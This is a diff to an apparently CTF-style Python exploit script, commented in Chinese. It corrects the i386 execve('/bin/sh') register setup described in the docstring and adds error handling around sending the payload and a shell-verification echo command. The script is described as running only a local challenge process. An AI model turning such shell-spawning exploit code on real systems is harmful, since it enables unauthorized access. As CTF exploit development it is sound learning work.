@@ -15,9 +15,9 @@
 目标系统调用（i386）：
     execve("/bin/sh", NULL, NULL)
     系统调用号 eax = 0xb
-    ebx = argv 指针（这里为 "/bin/sh" 的地址）
-    ecx = envp = 0
-    edx = 0
+    ebx = filename（这里为 "/bin/sh" 的地址）
+    ecx = argv = 0
+    edx = envp = 0
 
 本脚本只启动本地题目进程，不连接任何外部服务。
 """
@@ -80,6 +80,13 @@ def run_check(io, timeout: float, delay: float) -> bool:
     time.sleep(delay)
     try:
         io.sendline(b"echo STAGE3_OK_$((40 + 2))")
+    except (EOFError, OSError) as exc:
+        print(f"[!] 发送验证命令失败（进程可能已退出）：{exc}", file=sys.stderr)
+        return False
+    except Exception as exc:
+        print(f"[!] 发送验证命令时出错：{exc}", file=sys.stderr)
+        return False
+    try:
         out = io.recvuntil(marker, timeout=timeout)
     except EOFError:
         print("[!] shell 在返回标记前结束（EOF）", file=sys.stderr)
@@ -90,7 +97,10 @@ def run_check(io, timeout: float, delay: float) -> bool:
     if marker not in out:
         print(f"[!] 未在 {timeout}s 内看到 {marker.decode()}", file=sys.stderr)
         return False
-    io.sendline(b"exit")
+    try:
+        io.sendline(b"exit")
+    except Exception:
+        pass  # 进程可能已退出；不影响验证结果
     return True
 
 
@@ -156,8 +166,8 @@ def main() -> int:
             return 1
         try:
             io.sendline(payload)
-        except EOFError:
-            print("[!] 发送 payload 时进程已结束（EOF）", file=sys.stderr)
+        except (EOFError, OSError) as exc:
+            print(f"[!] 发送 payload 失败（进程可能已退出）：{exc}", file=sys.stderr)
             return 1
 
         if args.check:
